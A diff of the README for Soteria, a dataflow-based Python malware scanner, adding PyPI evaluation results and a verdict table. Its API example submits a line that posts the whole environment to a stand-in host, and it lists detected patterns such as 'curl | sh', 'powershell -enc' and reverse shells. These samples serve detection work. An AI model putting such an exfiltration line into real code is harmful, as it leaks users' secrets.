@@ -1,209 +1,144 @@
 # Soteria
 
 [![CI](https://github.com/manu-j3400/Soteria/actions/workflows/ci.yml/badge.svg)](https://github.com/manu-j3400/Soteria/actions/workflows/ci.yml)
-[![Tests](https://img.shields.io/badge/tests-154%20passing-brightgreen)](https://github.com/manu-j3400/Soteria/tree/main/tests)
 [![License: MIT](https://img.shields.io/badge/License-MIT-yellow.svg)](LICENSE)
-[![Python](https://img.shields.io/badge/python-3.13%2B-blue)](https://www.python.org)
 
-**Soteria** is a machine-learning security platform that detects malicious code, backdoors, and injected vulnerabilities by analyzing the *structural and behavioral DNA* of source code. Instead of relying on easily bypassable keyword searches, Soteria layers four independent detection engine: pattern matching, statistical entropy, a Random Forest ensemble over Abstract Syntax Trees, and a Graph Convolutional Network over control-flow graphs. All of this being used to give us a single verdict.
+**Soteria finds malware in Python code by tracing where data goes.** It follows
+values from sources (a network response, the whole environment, a credential
+file, a base64 decoder) to sinks (`exec`, a shell, an outbound request) and
+flags code only when that flow is actually there, with the line it happens on.
 
-The detection core is branded **Kyber**. Around it sits a suite of research-grade security engines (honeypot orchestration, APT hunting, SOC response, container-escape and memory-exploit detection) under `engines/`.
+It also lists ordinary security issues (SQL injection, weak crypto, hardcoded
+secrets) as things to review, but those never make code "malicious" on their own.
 
-🔗 **Live Site:** [trysoteria.live](https://trysoteria.live) · **API:** [a-c-i-d-1.onrender.com](https://a-c-i-d-1.onrender.com)
+🔗 **Live:** [trysoteria.live](https://trysoteria.live) · **API:** [a-c-i-d-1.onrender.com](https://a-c-i-d-1.onrender.com)
 
 ---
 
-## How It Works
+## Results on real PyPI uploads
 
-Every code submission flows through a layered detection pipeline. Each layer can independently raise the verdict; the highest-severity signal wins.
+The detection rules were built and measured on real PyPI traffic, not on a
+curated dataset. Full method and numbers: [`backend/eval_pypi/RESULTS.md`](backend/eval_pypi/RESULTS.md).
 
-| # | Layer | What it catches | Torch? |
-|---|-------|-----------------|--------|
-| 1 | **Pattern scan** | 1,498 vulnerability patterns across 13 languages (SQLi, RCE, hardcoded secrets, dependency confusion, typosquatting) | No |
-| 2 | **Entropy profiler** | Packed/obfuscated/encrypted payloads via Shannon entropy of string & byte literals | No |
-| 3 | **SNN temporal profiler** | Anomalous execution rhythm (decryption loops, unpacking, network probing) using a spiking neural network | Yes |
-| 4 | **RF ensemble** | 101-feature Random Forest vote (89 AST node counts + 12 engineered features) | No |
-| 5 | **GCN inference** | Structural intent via Graph Convolutional Network over the control-flow graph | Yes |
-| 6 | **Semgrep** *(optional)* | AST-level community rules as a fourth deep-scan layer | No |
+**Live held-out run** (Oct 19–20, 2026; rules frozen before collection): 1,593
+releases downloaded within minutes of publish.
 
-**Structural DNA.** Code is parsed to an AST, variable names and constants are anonymized by a custom `ast.NodeTransformer` (so renaming obfuscation fails), then vectorized into a numeric feature matrix:
+| Detector | Releases flagged | Malware caught | Precision |
+|---|---|---|---|
+| AST classifier (the old ML model) | 99.4% | 2 | ~0.02% |
+| **Dataflow rules (strong)** | **2.1% (20)** | **2** | **5.7% (raw 2 of 20)** |
 
-| Function | `Assign` | `Call` | `BinOp` | `Attribute` | **Label** |
-|---|---|---|---|---|---|
-| `calculate_total` | 2.0 | 1.0 | 3.0 | 0.0 | **0 (Clean)** |
-| `backdoor_shell` | 1.0 | 4.0 | 0.0 | 2.0 | **1 (Malicious)** |
+Both true positives were live malware: `pyyi` 2.5.0, a re-upload of a payload
+PyPI had already removed (base64 + gzip from a remote server, then `exec`),
+which was not yet in OSV or Datadog and was reported to PyPI; and `asurion`
+99.0.0, a dependency-confusion package. Known misses (`memories-core`,
+`hx-depconf-canary`) are documented in the results file.
 
-The GCN blends into the final score when its validation F1 ≥ 0.60, with an adaptive weight (0.2–0.6) scaled by model confidence.
+That gap is why the ML model no longer decides anything: it learned that
+"has imports" means malicious, and scoring per function guarantees a flag on
+almost every real package. Its score is still reported as `ml_probability`.
+
+---
+
+## What a scan returns
+
+```json
+{
+  "malicious": true,
+  "risk_level": "CRITICAL",
+  "reason": "Malicious behavior: remote code execution at line 9",
+  "vulnerabilities": [{
+    "line": 9, "severity": "CRITICAL", "pattern": "DATAFLOW:remote_code_exec",
+    "description": "Remote code execution in run_payload(): Data downloaded from the network reaches exec/eval/compile.",
+    "snippet": "exec(compile(blob, \"<p>\", \"exec\"))"
+  }],
+  "metadata": { "verdict_basis": "dataflow", "ml_probability": 0.1 }
+}
+```
+
+**How the verdict is decided** (`backend/src/malware_verdict.py`):
+
+| Evidence | Verdict | Risk |
+|---|---|---|
+| Strong dataflow finding (Python) | malicious | CRITICAL |
+| Malware signature: reverse shell, credential-file theft, C2 framework (other languages) | malicious | CRITICAL |
+| Noisy dataflow rule only (`decoded_exec`, `exfil_hostinfo`) | not malicious | HIGH |
+| Pattern issues only | not malicious | up to HIGH |
+| Nothing found | not malicious | LOW |
+
+Dataflow findings: remote code / command execution, environment and
+credential exfiltration, host beacons (hostname in a URL or DNS lookup),
+download-and-execute, shell downloaders (`curl | sh`, `powershell -enc`,
+`certutil`), reverse shells. Taint is followed across functions, including
+values passed as arguments (`backend/src/dataflow_rules_v4.py`). Nothing is
+executed; it is all static analysis of the AST.
+
+---
+
+## Scope
+
+- **Malware detection:** Python. This is what was measured.
+- **Issue patterns:** ~820 hand-written patterns across Python, JavaScript /
+  TypeScript, Java, Go, Rust, C/C++, C#, PHP, Ruby. These are review hints, not
+  a measured detector.
+- Snippets and single files. The PyPI evaluation scored whole packages; the
+  same rules run per file here, so cross-file flows in a pasted snippet can be missed.
 
 ---
 
 ## Architecture
 
 ```
-┌──────────────┐      HTTPS       ┌────────────────────┐
-│   Frontend   │  ───────────────▶│     Middleware     │
-│ React + Vite │  /analyze, /auth │  Flask (app.py)    │
-│  (Vercel)    │◀───────────────  │  JWT · SQLite      │
-└──────────────┘   verdict JSON   └─────────┬──────────┘
-       │                                     │ sys.path
-   Supabase                                  ▼
-   (auth)                          ┌────────────────────┐
-                                   │   backend/src/     │
-                                   │  AST · GCN · SNN   │
-                                   │  entropy · patterns│
-                                   └────────────────────┘
+Frontend (React + Vite, Vercel) ──HTTPS──▶ API (Flask, middleware/app.py, Render)
+       │                                         │
+   Supabase auth                     backend/src/: dataflow rules, verdict,
+                                     pattern db, entropy, tree-sitter parsing
 ```
 
-- **Frontend** — React 18, Vite 6, TypeScript, Tailwind CSS 4, Framer Motion. Hosted on Vercel. Auth via Supabase.
-- **Middleware** (`middleware/app.py`) — production Flask API: JWT auth, SQLite scan history, rate limiting, 24h result caching, webhook notifications, online retraining, model-drift detection. ~1,800 lines.
-- **Backend** (`backend/src/`) — the ML/analysis modules the middleware imports at runtime.
-- **Engines** (`engines/`) — standalone research security engines (see below).
+- **API** (`middleware/app.py`): `/analyze`, `/batch-scan`, `/github-scan`,
+  auth (own JWTs and verified Supabase tokens), scan history, rate limiting,
+  result cache, webhooks for malicious scans.
+- **Detection** (`backend/src/`): `malware_verdict.py`, `dataflow_rules_v4.py`,
+  `vulnerability_db.py`, `entropy_profiler.py`, `treesitter_parser.py`.
+- **Evaluation** (`backend/eval_pypi/`): PyPI / npm fetchers, scoring,
+  precision with confidence intervals, label sheets, live collector.
 
 ---
 
-## Security Engines (`engines/`)
-
-The detection core is **Kyber**. Additional engines target distinct threat surfaces:
-
-| Engine | Purpose |
-|--------|---------|
-| **Kyber** | Multi-modal deep program analysis: TDA manifolds, Siamese GCN IR verification, SNN temporal profiling |
-| **DeceptiNet** | Adaptive honeypot orchestrator — hypergame-theoretic DRL (PPO + belief-state particle filter) |
-| **SymbAPT** | Neurosymbolic APT hunter — differentiable MITRE ATT&CK rules + Kafka streaming |
-| **RLShield** | Multi-agent MAPPO SOC response orchestrator with Wazuh integration |
-| **AgentShield** | DOM Merkle-hash TOCTOU detector for browser-use agents (Rust) |
-| **ContainerGuard** | Container-escape detection (GNN over syscall graphs: `unshare`, `pivot_root`, `chroot`) |
-| **MemShield** | Memory-exploit detection (ROP-chain detection, heap-spray analysis, taint tracking) |
-| **Ruflo** | MCP server exposing Soteria's scanning API as tools for Claude/Ruflo agents |
-
----
-
-## Tech Stack
-
-- **Languages:** Python 3.13+, TypeScript, Rust
-- **ML / analysis:** scikit-learn, PyTorch, PyTorch Geometric (GCN), `ast`, tree-sitter (13 languages), pandas, joblib
-- **Backend:** Flask, PyJWT, bcrypt, FPDF2 (reporting), flasgger (OpenAPI), gunicorn
-- **Frontend:** React 18, Vite 6, Tailwind CSS 4, Framer Motion, Radix UI, Supabase
-- **Infra:** Docker, GitHub Actions, Render (API), Vercel (frontend)
-
----
-
-## Quick Start
-
-### Prerequisites
-- Python 3.13+
-- Node.js 18+ (frontend)
-- Rust toolchain (only for AgentShield)
-
-### Backend / Middleware
+## Quick start
 
 ```bash
-# from repo root
 pip install -r backend/requirements.txt
+JWT_SECRET=$(python -c "import secrets;print(secrets.token_hex(32))") python -m middleware.app   # :5001
 
-# run the production middleware API
-cd middleware
-python app.py          # serves on http://localhost:5000
+cd frontend && npm install && npm run dev                                                          # :5173
 ```
 
-### Frontend
-
-```bash
-cd frontend
-npm install
-# create frontend/.env.local with VITE_SUPABASE_URL + VITE_SUPABASE_ANON_KEY
-npm run dev                          # http://localhost:5173
-```
-
-Required frontend env vars:
-
-| Variable | Purpose |
-|----------|---------|
-| `VITE_SUPABASE_URL` | Supabase project URL (auth) |
-| `VITE_SUPABASE_ANON_KEY` | Supabase anon key |
-| `VITE_POSTHOG_KEY` | *(optional)* PostHog analytics — omit to disable |
-
-### Docker
-
-```bash
-docker compose up --build
-```
-
----
-
-## API Reference
-
-The middleware exposes a REST API. Interactive docs are at `/apidocs` (Swagger UI) when `flasgger` is installed.
-
-**Core scanning**
-
-| Method | Endpoint | Description |
-|--------|----------|-------------|
-| `POST` | `/analyze` | Scan a single code snippet → verdict + vulnerabilities |
-| `POST` | `/batch-scan` | Scan multiple files |
-| `POST` | `/deep-scan` | Full multi-layer deep scan |
-| `POST` | `/github-scan` | Scan a GitHub repository |
-| `POST` | `/generate-report` | PDF executive summary |
-
-**Auth & history**
-
-| Method | Endpoint | Description |
-|--------|----------|-------------|
-| `POST` | `/api/auth/signup` · `/login` · `/logout` | JWT authentication |
-| `GET`  | `/scan-history` | Authenticated scan history |
-| `GET`  | `/api/scan-history/export` | CSV export |
-| `POST` | `/github/pkce/state` · `/github/token` | GitHub OAuth (PKCE) |
-
-**Model ops (admin)**
-
-| Method | Endpoint | Description |
-|--------|----------|-------------|
-| `POST` | `/api/admin/retrain` | Trigger online retrain |
-| `GET`  | `/api/admin/retrain/status` · `/history` | Retrain state + persistent log |
-| `GET`  | `/api/model/drift` | KL-divergence drift detection |
-| `GET`  | `/model-stats` · `/api/engines/status` | Engine + model health |
-
-Example:
+Frontend needs `VITE_SUPABASE_URL` and `VITE_SUPABASE_ANON_KEY` in
+`frontend/.env.local`. API options are listed in `.env.example`
+(`SUPABASE_URL` to accept website sign-ins, `TRUSTED_PROXY_COUNT`, GitHub OAuth).
 
 ```bash
 curl -X POST https://a-c-i-d-1.onrender.com/analyze \
   -H "Content-Type: application/json" \
-  -d '{"code": "import os\nos.system(input())"}'
+  -d '{"code": "import os, requests\nrequests.post(\"https://x.example\", json=dict(os.environ))"}'
 ```
 
----
-
-## Project Structure
-
-```
-.
-├── middleware/app.py        # Production Flask API (JWT, SQLite, retraining, drift)
-├── backend/
-│   ├── src/                 # AST/GCN/SNN/entropy/pattern modules
-│   ├── CSV_master/          # Training data
-│   └── ML_master/           # Serialized models (acidModel.pkl, acidModel_gcn.pt)
-├── frontend/                # React + Vite dashboard
-├── engines/                 # Kyber + research security engines
-├── tests/  backend/tests/   # 154 tests
-└── .github/workflows/       # CI: ci.yml, middleware-ci.yml, kyber-pr-check.yml
-```
-
----
-
-## Testing
+## Tests
 
 ```bash
-# full suite (154 tests)
-python3 -m pytest tests/ backend/tests/
-
-# frontend type-check + build
+python -m pytest tests backend/tests          # API, auth, dataflow rules, detection benchmark
 cd frontend && npx tsc --noEmit && npm run build
 ```
 
-**CI** runs the middleware test suite, mypy type-checking, and (on PRs) the Kyber taint-analysis check via GitHub Actions.
+`tests/detection_samples.py` holds 10 malicious and 10 benign samples modelled
+on the PyPI findings; `tests/test_detection_benchmark.py` requires every
+malicious one to be flagged with its line and no benign one to be called
+malicious, whatever the ML score says.
 
----
+Older research engines (honeypots, APT hunting, SNN profiler, Rust agents) and
+the sales automation scripts live on the `experimental` branch.
 
 ## License
 
-MIT — see [LICENSE](LICENSE).
+MIT, see [LICENSE](LICENSE).
